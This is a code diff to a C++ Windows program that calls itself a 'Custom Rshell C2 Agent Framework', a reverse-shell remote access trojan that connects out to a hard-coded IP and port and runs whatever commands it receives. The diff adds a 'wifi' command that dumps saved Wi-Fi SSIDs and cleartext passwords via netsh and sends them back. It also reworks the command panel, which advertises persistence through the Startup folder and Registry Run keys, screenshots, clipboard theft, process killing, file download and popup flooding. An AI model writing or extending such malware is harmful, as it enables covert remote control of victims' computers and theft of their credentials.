@@ -10,6 +10,8 @@
 #include <chrono>
 #include <shlobj.h>
 #include <urlmon.h>
+#include <sstream>
+#include <iomanip>
 
 #pragma comment(lib, "Shell32.lib")
 #pragma comment(lib, "ws2_32.lib")
@@ -18,6 +20,7 @@ using namespace std;
 
 string returnPrompt();
 void messagesFlood(string msg, int count);
+string returnCommandPannel();
 
 int main() {
     WSADATA wsaData;
@@ -33,7 +36,7 @@ int main() {
     sockaddr_in serverAddr;
     serverAddr.sin_family = AF_INET;
     serverAddr.sin_port = htons(5555);
-    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.28");
+    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.10");
 
     if (connect(sock, (sockaddr*)&serverAddr, sizeof(serverAddr)) != 0) {
         return 1;
@@ -58,18 +61,30 @@ int main() {
     banner += yellow + "[!] Custom Rshell C2 Agent Framework\r\n";
     banner += green + "[+] Connection established successfully!\r\n";
     banner += cyan + "-------------------------------------------------------\r\n";
-    banner += blue + "[ COMMAND PANEL ]\r\n";
-    banner += reset + "sysinfo  - Gather victim system information\r\n";
-    banner += reset + "persist  - Copy agent to Startup folder\r\n";
-    banner += reset + "popup    - Spawn a MessageBox on victim. args: (string msg)\r\n";
-    banner += reset + "popflood - Flood the screen with popups. args: (string msg, int count)\r\n";
-    banner += reset + "download - Download a remote file. args: (string filename, string destPath)\r\n";
-    banner += reset + "screenshot [path] - Capture victim screen as BMP\r\n";
-    banner += reset + "getclipboard - get the current clipboard of target user.\r\n";
-    banner += reset + "kill - kill any process on the target machine using its PID. args: (int pid)\r\n";
-    banner += reset + "rg_persist - add a registery run key on the target machine.\r\n";
-    banner += reset + "show cmd - List this command pannel\r\n";
-    banner += reset + "exit     - Terminate the connection\r\n";
+    banner += blue + "          [ COMMAND PANEL ]\r\n";
+    banner += cyan + "-------------------------------------------------------\r\n";
+
+    auto addRow = [&](const string& cmd, const string& desc) {
+        std::ostringstream ss;
+        ss << " " << std::left << std::setw(22) << cmd << " | " << desc << "\r\n";
+        banner += reset + ss.str();
+    };
+
+    addRow("COMMAND", "DESCRIPTION");
+    banner += cyan + "-------------------------------------------------------\r\n";
+    addRow("sysinfo", "Gather victim system information");
+    addRow("persist", "Copy agent to Startup folder");
+    addRow("popup <msg>", "Spawn a MessageBox on victim");
+    addRow("popflood <msg> <count>", "Flood the screen with popups");
+    addRow("download <url> <path>", "Download a remote file to disk");
+    addRow("screenshot [path]", "Capture victim screen as BMP");
+    addRow("getclipboard", "Get current clipboard of target user");
+    addRow("kill <pid>", "Kill process on target by PID");
+    addRow("rg_persist", "Add Registry Run key persistence");
+    addRow("wifi", "List saved Wi-Fi SSIDs + passwords");
+    addRow("show cmd", "List this command panel");
+    addRow("exit", "Terminate the connection");
+    banner += cyan + "-------------------------------------------------------\r\n";
     banner += yellow + "[!] also acts as a regular reverse shell\r\n";
     banner += cyan + "=======================================================\r\n\r\n" + reset;
     
@@ -285,23 +300,9 @@ int main() {
         }
 
         if (cleanCommand == "show cmd") {
-            string avalCommands = cyan + "\n-------------------------------------------------------\r\n";
-            avalCommands += blue + "[ COMMAND PANEL ]\r\n";
-            avalCommands += reset + "sysinfo  - Gather victim system information\r\n";
-            avalCommands += reset + "persist  - Copy agent to Startup folder\r\n";
-            avalCommands += reset + "popup    - Spawn a MessageBox on victim. args: (string msg)\r\n";
-            avalCommands += reset + "popflood - Flood the screen with popups. args: (string msg, int count)\r\n";
-            avalCommands += reset + "download - Download a remote file. args: (string filename, string destPath)\r\n";
-            avalCommands += reset + "screenshot [path] - Capture victim screen as BMP\r\n";
-            avalCommands += reset + "getclipboard - get the current clipboard of target user.\r\n";
-            avalCommands += reset + "kill - kill any process on the target machine using its PID. args: (int pid)\r\n";
-            avalCommands += reset + "rg_persist - add a registery run key on the target machine.\r\n";
-            avalCommands += reset + "show cmd - List this command pannel\r\n";
-            avalCommands += reset + "exit     - Terminate the connection\r\n";
-            avalCommands += yellow + "[!] also acts as a regular reverse shell\r\n";
-            avalCommands += cyan + "=======================================================\r\n\r\n" + reset;
+            string pannel = returnCommandPannel();
             string prompt = returnPrompt();
-            send(sock, avalCommands.c_str(), avalCommands.length(), 0);
+            send(sock, pannel.c_str(), pannel.length(), 0);
             send(sock, prompt.c_str(), prompt.length(), 0);
             continue; 
         }
@@ -512,6 +513,91 @@ int main() {
             continue;
         }
 
+        if (cleanCommand == "wifi") {
+            FILE* pipe = _popen("netsh wlan show profiles", "r");
+            std::vector<std::string> userProfiles;
+
+            if (pipe != NULL) {
+                char outputBuffer[1024];
+                string output;
+
+                while (fgets(outputBuffer, sizeof(outputBuffer), pipe) != NULL) {
+                    output += outputBuffer;
+                }
+
+                std::istringstream iss(output);
+                std::string line;
+                while (std::getline(iss, line)) {
+                    if (line.find("All User Profile") != std::string::npos) {
+                        size_t colon = line.find(':');     
+                        if (colon != std::string::npos) {
+                            std::string name = line.substr(colon + 1);   
+
+                            while (!name.empty() && (name.front() == ' ' || name.front() == '\t')) {
+                                name.erase(name.begin());
+                            }
+
+                            while (!name.empty() && (name.back() == '\r' || name.back() == '\n' || name.back() == ' ')) {
+                                name.pop_back();
+                            }
+                            if (!name.empty() && name != "<None>") userProfiles.push_back(name);
+                        }
+                    }
+                }
+
+                _pclose(pipe);
+
+                string res = "\n[+] Saved Wi-Fi Profiles\r\n";
+                res += "========================================\r\n";
+                res += " SSID                    | Password\r\n";
+                res += "----------------------------------------\r\n";
+
+                for (const auto& profile : userProfiles) {
+                    string cmd = "netsh wlan show profile name=\"" + profile + "\" key=clear";
+                    FILE* newPipe = _popen(cmd.c_str(), "r");
+
+                    if (newPipe != NULL) {
+                        char outputBuffer[1024];
+                        string profileNetshOutput;
+
+                        while (fgets(outputBuffer, sizeof(outputBuffer), newPipe) != NULL) {
+                            profileNetshOutput += outputBuffer;
+                        }
+
+                        _pclose(newPipe);
+
+                        string psk = "(no key)";                 // default, for profiles without Key Content
+                        std::istringstream iss2(profileNetshOutput);
+                        std::string line2;
+                        while (std::getline(iss2, line2)) {
+                            if (line2.find("Key Content") != std::string::npos) {
+                                size_t c = line2.find(':');
+                                if (c != std::string::npos) {
+                                    psk = line2.substr(c + 1);
+                                    break;                
+                                }
+                            }
+                        }
+
+                    while (!psk.empty() && (psk.front() == ' ' || psk.front() == '\t')) psk.erase(psk.begin());
+                    while (!psk.empty() && (psk.back() == '\r' || psk.back() == '\n' || psk.back() == ' ')) psk.pop_back();
+                    std::ostringstream row;
+                    row << " " << std::left << std::setw(24) << profile << "| " << psk << "\r\n";
+                    res += row.str();
+                    }
+                    else {
+                        res += " - " + profile + " | (failed to query)\r\n";
+                    }
+                }
+
+                res += "========================================\r\n\n";
+                send(sock, res.c_str(), res.length(), 0);
+                string prompt = returnPrompt();
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+        }
+
         FILE* pipe = _popen(commandBuffer, "r");
         if (pipe != NULL) {
             char outputBuffer[1024];
@@ -521,7 +607,7 @@ int main() {
             }
 
             _pclose(pipe);
-
+            
             string prompt = returnPrompt();
             send(sock, prompt.c_str(), prompt.length(), 0);
         }
@@ -563,6 +649,46 @@ void messagesFlood(string msg, int count) {
             SetWindowPos(hwnd, NULL, randomX, randomY, 0, 0, SWP_NOSIZE | SWP_NOZORDER | SWP_SHOWWINDOW);
         }
     }
+}
+
+string returnCommandPannel() {
+    string red = "\033[1;31m";
+    string green = "\033[1;32m";
+    string yellow = "\033[1;33m";
+    string blue = "\033[1;34m";
+    string cyan = "\033[1;36m";
+    string reset = "\033[0m";
+    
+    string banner = "\r\n";
+    banner += cyan + "-------------------------------------------------------\r\n";
+    banner += blue + "       [ COMMAND PANEL ]\r\n";
+    banner += cyan + "-------------------------------------------------------\r\n";
+
+    auto addRow = [&](const string& cmd, const string& desc) {
+        std::ostringstream ss;
+        ss << " " << std::left << std::setw(22) << cmd << " | " << desc << "\r\n";
+        banner += reset + ss.str();
+    };
+
+    addRow("COMMAND", "DESCRIPTION");
+    banner += cyan + "-------------------------------------------------------\r\n";
+    addRow("sysinfo", "Gather victim system information");
+    addRow("persist", "Copy agent to Startup folder");
+    addRow("popup <msg>", "Spawn a MessageBox on victim");
+    addRow("popflood <msg> <count>", "Flood the screen with popups");
+    addRow("download <url> <path>", "Download a remote file to disk");
+    addRow("screenshot [path]", "Capture victim screen as BMP");
+    addRow("getclipboard", "Get current clipboard of target user");
+    addRow("kill <pid>", "Kill process on target by PID");
+    addRow("rg_persist", "Add Registry Run key persistence");
+    addRow("wifi", "List saved Wi-Fi SSIDs + passwords");
+    addRow("show cmd", "List this command panel");
+    addRow("exit", "Terminate the connection");
+    banner += cyan + "-------------------------------------------------------\r\n";
+    banner += yellow + "[!] also acts as a regular reverse shell\r\n";
+    banner += cyan + "=======================================================\r\n\r\n" + reset;
+
+    return banner;
 }
 
 string returnPrompt() {
